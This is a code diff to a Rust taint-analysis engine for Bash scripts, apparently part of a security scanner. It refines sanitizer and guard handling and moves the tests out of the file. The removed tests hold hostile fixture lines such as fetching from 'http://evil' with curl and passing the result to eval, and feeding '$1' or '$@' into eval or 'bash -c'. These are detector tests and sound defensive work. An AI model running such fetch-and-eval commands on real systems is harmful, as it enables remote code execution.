@@ -49,6 +49,9 @@ use crate::rules::taint_engine::{node_text, taint_finding_for_node, TaintState};
 pub use crate::rules::taint_engine::{NodeMatcher, TaintFinding, TaintSpec};
 use tree_sitter::Node;
 
+mod guards;
+use guards::{rewrites_positional_parameters, scope_guard_clears, ResolvedPaths};
+
 // ─── Public API ──────────────────────────────────────────────────────────────
 
 /// Run the Bash taint engine over the top-level program scope and every
@@ -65,14 +68,32 @@ pub fn analyze_tree(
     // Scope 1: the top-level program body (statements not inside any function).
     let mut top_state = TaintState::default();
     seed_parameter_sources(root, spec, &mut top_state);
-    walk_scope(root, source, spec, &mut top_state, &mut findings, true);
+    let mut top_resolved = ResolvedPaths::default();
+    walk_scope(
+        root,
+        source,
+        spec,
+        &mut top_state,
+        &mut top_resolved,
+        &mut findings,
+        true,
+    );
 
     // Scope 2..n: each function body, analyzed independently.
     collect_function_defs(root, &mut |func| {
         if let Some(body) = func.child_by_field_name("body") {
             let mut state = TaintState::default();
             seed_parameter_sources(func, spec, &mut state);
-            walk_scope(body, source, spec, &mut state, &mut findings, false);
+            let mut resolved = ResolvedPaths::default();
+            walk_scope(
+                body,
+                source,
+                spec,
+                &mut state,
+                &mut resolved,
+                &mut findings,
+                false,
+            );
         }
     });
 
@@ -211,7 +232,7 @@ fn path_traversal_spec() -> TaintSpec {
     TaintSpec {
         sources: bash_taint_sources(),
         sinks: bash_taint_path_sinks(),
-        sanitizers: bash_taint_sanitizers(),
+        sanitizers: Vec::new(),
     }
 }
 
@@ -235,7 +256,7 @@ fn ssrf_spec() -> TaintSpec {
     TaintSpec {
         sources: bash_taint_sources(),
         sinks: bash_taint_url_sinks(),
-        sanitizers: bash_taint_sanitizers(),
+        sanitizers: Vec::new(),
     }
 }
 
@@ -337,6 +358,12 @@ fn direct_final_exit(node: Node<'_>, source: &str) -> bool {
     saw_body_command && final_command_is_exit
 }
 
+/// Return a node's last named child.
+fn last_named_child(node: Node<'_>) -> Option<Node<'_>> {
+    let n = node.named_child_count();
+    n.checked_sub(1).and_then(|i| node.named_child(i as u32))
+}
+
 /// Return a node's only named child.
 fn only_named_child(node: Node<'_>) -> Option<Node<'_>> {
     if node.named_child_count() == 1 {
@@ -356,6 +383,7 @@ fn walk_scope(
     source: &str,
     spec: &TaintSpec,
     state: &mut TaintState,
+    resolved: &mut ResolvedPaths,
     findings: &mut Vec<TaintFinding>,
     skip_functions: bool,
 ) {
@@ -372,25 +400,49 @@ fn walk_scope(
         None
     };
 
+    // A fail-closed allowlist / fixed-prefix guard directly in the scope body.
+    let guard_clears = scope_guard_clears(node, source, spec, resolved);
+
     match node.kind() {
-        "variable_assignment" => handle_assignment(node, source, spec, state),
+        "variable_assignment" => {
+            handle_assignment(node, source, spec, state);
+            resolved.assigned(node, source);
+        }
+        "for_statement" => resolved.looped(node, source),
         "command" => {
+            resolved.written_by_command(node, source);
             // `read VAR` / `mapfile VAR` reads untrusted stdin into VAR. When the
             // spec lists the builtin as a source, taint the variables it writes
             // before treating the node as a possible sink.
             handle_read_source(node, source, spec, state);
             handle_command(node, source, spec, state, findings);
+            // `shift` and `set --` rewrite the positional parameters, so a value
+            // cleared by an earlier guard is untrusted input again.
+            if rewrites_positional_parameters(node, source) {
+                seed_parameter_sources(node, spec, state);
+            }
         }
         _ => {}
     }
 
     let mut cursor = node.walk();
     for child in node.children(&mut cursor) {
-        walk_scope(child, source, spec, state, findings, skip_functions);
+        walk_scope(
+            child,
+            source,
+            spec,
+            state,
+            resolved,
+            findings,
+            skip_functions,
+        );
     }
 
     if let Some(variable) = release_version_guard {
         state.clear(node_text(variable, source));
+    }
+    for variable in guard_clears {
+        state.clear(&variable);
     }
 }
 
@@ -566,7 +618,10 @@ fn expansion_taint(node: Node<'_>, source: &str, state: &TaintState) -> Option<(
 /// If `subst` is a `command_substitution` whose relevant command name matches a
 /// source `Call` matcher, return the source description.
 fn command_substitution_source(subst: Node<'_>, source: &str, spec: &TaintSpec) -> Option<String> {
-    let names = substitution_command_names(subst, source);
+    let names: Vec<String> = substitution_commands(subst)
+        .into_iter()
+        .filter_map(|cmd| command_name(cmd, source))
+        .collect();
     for matcher in &spec.sources {
         if let NodeMatcher::Call {
             canonical,
@@ -581,17 +636,49 @@ fn command_substitution_source(subst: Node<'_>, source: &str, spec: &TaintSpec) 
     None
 }
 
-/// True if `value` is a `command_substitution` whose command name matches a
-/// sanitizer `Call` matcher (e.g. `$(realpath "$x")`).
+/// True if `value` is a `command_substitution` consisting of a single command
+/// matching a sanitizer `Call` matcher (e.g. `$(printf '%q' "$x")` for command injection).
 fn value_is_sanitized(value: Node<'_>, source: &str, spec: &TaintSpec) -> bool {
     if value.kind() != "command_substitution" {
         return false;
     }
-    let names = substitution_command_names(value, source);
+    let cmds = substitution_commands(value);
+    let [cmd] = cmds.as_slice() else {
+        return false;
+    };
+    let Some(name) = command_name(*cmd, source) else {
+        return false;
+    };
     spec.sanitizers.iter().any(|m| match m {
-        NodeMatcher::Call { canonical, .. } => names.iter().any(|n| n == canonical),
+        NodeMatcher::Call { canonical, .. } if canonical == &name => {
+            if canonical == "printf" {
+                printf_uses_percent_q(*cmd, source)
+            } else {
+                true
+            }
+        }
         _ => false,
     })
+}
+
+fn printf_uses_percent_q(cmd: Node<'_>, source: &str) -> bool {
+    let mut cursor = cmd.walk();
+    for child in cmd.named_children(&mut cursor) {
+        if child.kind() == "command_name" || child.kind() == "variable_assignment" {
+            continue;
+        }
+        let raw = node_text(child, source).trim();
+        if raw.starts_with('-') && raw != "--" {
+            continue;
+        }
+        if raw == "--" {
+            continue;
+        }
+        let unquoted = raw.trim_matches(|c| c == '\'' || c == '"');
+        let specifiers = unquoted.replace("%%", "");
+        return specifiers.contains("%q") && !specifiers.replace("%q", "").contains('%');
+    }
+    false
 }
 
 /// Find a sink description for a command whose name is `cmd`.
@@ -607,24 +694,20 @@ fn sink_for_command(cmd: &str, spec: &TaintSpec) -> Option<String> {
 
 // ─── AST helpers ────────────────────────────────────────────────────────────
 
-/// All command names appearing inside a command substitution (`$(cmd ...)`,
-/// `$(a | b | c)`). Used so a source matcher keyed by any stage of a pipeline
-/// fires.
-fn substitution_command_names(subst: Node<'_>, source: &str) -> Vec<String> {
-    let mut names = Vec::new();
-    collect_command_names(subst, source, &mut names);
-    names
+/// All `command` nodes appearing inside a command substitution (`$(cmd ...)`).
+fn substitution_commands(subst: Node<'_>) -> Vec<Node<'_>> {
+    let mut cmds = Vec::new();
+    collect_commands(subst, &mut cmds);
+    cmds
 }
 
-fn collect_command_names(node: Node<'_>, source: &str, out: &mut Vec<String>) {
+fn collect_commands<'a>(node: Node<'a>, out: &mut Vec<Node<'a>>) {
     if node.kind() == "command" {
-        if let Some(name) = command_name(node, source) {
-            out.push(name);
-        }
+        out.push(node);
     }
     let mut cursor = node.walk();
     for child in node.children(&mut cursor) {
-        collect_command_names(child, source, out);
+        collect_commands(child, out);
     }
 }
 
@@ -665,246 +748,5 @@ where
     }
 }
 
-// ─── Tests ────────────────────────────────────────────────────────────────────
-
 #[cfg(test)]
-mod tests {
-    use super::*;
-    use crate::engine::parser::parse_file;
-    use crate::Language;
-
-    fn call(canonical: &str, desc: &str) -> NodeMatcher {
-        NodeMatcher::Call {
-            canonical: canonical.into(),
-            description: desc.into(),
-        }
-    }
-
-    fn run(src: &str, spec: &TaintSpec) -> Vec<TaintFinding> {
-        let tree = parse_file(src, Language::Bash).expect("parse");
-        analyze_tree(tree.root_node(), src, spec, None)
-    }
-
-    fn curl_to_eval() -> TaintSpec {
-        TaintSpec {
-            sources: vec![call("curl", "$(curl ...)")],
-            sinks: vec![call("eval", "eval")],
-            sanitizers: vec![],
-        }
-    }
-
-    #[test]
-    fn curl_substitution_to_eval_fires() {
-        let src = r#"
-out=$(curl http://evil)
-eval "$out"
-"#;
-        let f = run(src, &curl_to_eval());
-        assert_eq!(f.len(), 1, "curl -> eval must fire, got {:?}", f);
-        assert!(f[0].sink_description.contains("eval"));
-    }
-
-    #[test]
-    fn curl_to_eval_inside_function_fires() {
-        let src = r#"
-g() {
-  out=$(curl http://evil)
-  eval "$out"
-}
-"#;
-        let f = run(src, &curl_to_eval());
-        assert_eq!(
-            f.len(),
-            1,
-            "curl -> eval in function must fire, got {:?}",
-            f
-        );
-    }
-
-    #[test]
-    fn pipeline_jq_source_to_eval_fires() {
-        let src = r#"
-data=$(cat | jq -r '.x')
-eval "$data"
-"#;
-        let spec = TaintSpec {
-            sources: vec![call("jq", "$(... | jq ...)")],
-            sinks: vec![call("eval", "eval")],
-            sanitizers: vec![],
-        };
-        let f = run(src, &spec);
-        assert_eq!(f.len(), 1, "jq pipeline -> eval must fire, got {:?}", f);
-    }
-
-    #[test]
-    fn clean_literal_no_finding() {
-        let src = r#"
-out="hello"
-eval "$out"
-"#;
-        let f = run(src, &curl_to_eval());
-        assert_eq!(f.len(), 0, "literal assignment must not fire");
-    }
-
-    #[test]
-    fn sanitizer_kills_taint() {
-        let src = r#"
-raw=$(curl http://evil)
-safe=$(realpath "$raw")
-eval "$safe"
-"#;
-        let spec = TaintSpec {
-            sources: vec![call("curl", "$(curl ...)")],
-            sinks: vec![call("eval", "eval")],
-            sanitizers: vec![call("realpath", "realpath")],
-        };
-        let f = run(src, &spec);
-        assert_eq!(
-            f.len(),
-            0,
-            "realpath sanitizer must clear taint, got {:?}",
-            f
-        );
-    }
-
-    #[test]
-    fn untainted_variable_near_miss() {
-        let src = r#"
-out=$(curl http://evil)
-safe="ls"
-eval "$safe"
-"#;
-        let f = run(src, &curl_to_eval());
-        assert_eq!(f.len(), 0, "eval of a clean variable must not fire");
-    }
-
-    // ── built-in command-injection spec ──────────────────────────────────
-
-    #[test]
-    fn positional_param_to_eval_fires() {
-        let src = "eval \"$1\"\n";
-        let f = run(src, &command_injection_spec());
-        assert_eq!(f.len(), 1, "$1 -> eval must fire, got {:?}", f);
-        assert!(f[0].source_description.contains("shell parameter"));
-    }
-
-    #[test]
-    fn special_param_at_to_bash_c_fires() {
-        let src = "bash -c \"$@\"\n";
-        let f = run(src, &command_injection_spec());
-        assert_eq!(f.len(), 1, "$@ -> bash -c must fire, got {:?}", f);
-        assert!(f[0].sink_description.contains("bash"));
-    }
-
-    #[test]
-    fn read_builtin_to_eval_fires() {
-        let src = "read userinput\neval \"$userinput\"\n";
-        let f = run(src, &command_injection_spec());
-        assert_eq!(f.len(), 1, "read -> eval must fire, got {:?}", f);
-        assert!(f[0].source_description.contains("read"));
-    }
-
-    #[test]
-    fn printf_q_sanitizer_kills_param_taint() {
-        let src = "safe=$(printf '%q' \"$1\")\neval \"$safe\"\n";
-        let f = run(src, &command_injection_spec());
-        assert_eq!(f.len(), 0, "printf %q must sanitize, got {:?}", f);
-    }
-
-    #[test]
-    fn literal_command_no_finding() {
-        let src = "eval \"ls -la\"\n";
-        let f = run(src, &command_injection_spec());
-        assert_eq!(f.len(), 0, "literal eval must not fire, got {:?}", f);
-    }
-    #[test]
-    fn strict_fail_closed_release_version_guard_sanitizes_ssrf_taint() {
-        let src = r#"
-VERSION="$1"
-if [[ ! "${VERSION}" =~ ^v[0-9]+\.[0-9]+\.[0-9]+(-[0-9A-Za-z][0-9A-Za-z.-]*)?$ ]]; then
-    echo "invalid release version"
-    exit 1
-fi
-BASE_URL="https://github.com/example/releases/download/${VERSION}"
-curl --fail "$BASE_URL"
-"#;
-        let f = run(src, &ssrf_spec());
-        assert!(
-            f.is_empty(),
-            "strict fail-closed release guard must sanitize SSRF flow, got {:?}",
-            f
-        );
-    }
-
-    #[test]
-    fn unguarded_release_version_url_reaches_curl() {
-        let src = r#"
-VERSION="$1"
-BASE_URL="https://github.com/example/releases/download/${VERSION}"
-curl --fail "$BASE_URL"
-"#;
-        let f = run(src, &ssrf_spec());
-        assert_eq!(
-            f.len(),
-            1,
-            "unguarded release URL must reach curl, got {:?}",
-            f
-        );
-    }
-
-    #[test]
-    fn arbitrary_regex_guard_does_not_sanitize_ssrf_taint() {
-        let src = r#"
-VERSION="$1"
-if [[ ! "${VERSION}" =~ ^v.*$ ]]; then
-    exit 1
-fi
-BASE_URL="https://github.com/example/releases/download/${VERSION}"
-curl --fail "$BASE_URL"
-"#;
-        let f = run(src, &ssrf_spec());
-        assert_eq!(
-            f.len(),
-            1,
-            "an arbitrary regex guard must not sanitize SSRF taint, got {:?}",
-            f
-        );
-    }
-
-    #[test]
-    fn release_version_regex_requires_rejection_exit() {
-        let src = r#"
-VERSION="$1"
-if [[ ! "${VERSION}" =~ ^v[0-9]+\.[0-9]+\.[0-9]+(-[0-9A-Za-z][0-9A-Za-z.-]*)?$ ]]; then
-    echo "invalid release version"
-fi
-BASE_URL="https://github.com/example/releases/download/${VERSION}"
-curl --fail "$BASE_URL"
-"#;
-        let f = run(src, &ssrf_spec());
-        assert_eq!(
-            f.len(),
-            1,
-            "a release regex without a rejection exit must not sanitize taint, got {:?}",
-            f
-        );
-    }
-
-    #[test]
-    fn rejected_release_version_branch_remains_tainted() {
-        let src = r#"
-VERSION="$1"
-if [[ ! "${VERSION}" =~ ^v[0-9]+\.[0-9]+\.[0-9]+(-[0-9A-Za-z][0-9A-Za-z.-]*)?$ ]]; then
-    curl --fail "https://example.invalid/${VERSION}"
-    exit 1
-fi
-"#;
-        let f = run(src, &ssrf_spec());
-        assert_eq!(
-            f.len(),
-            1,
-            "a sink before the rejection exit must retain taint, got {:?}",
-            f
-        );
-    }
-}
+mod tests;
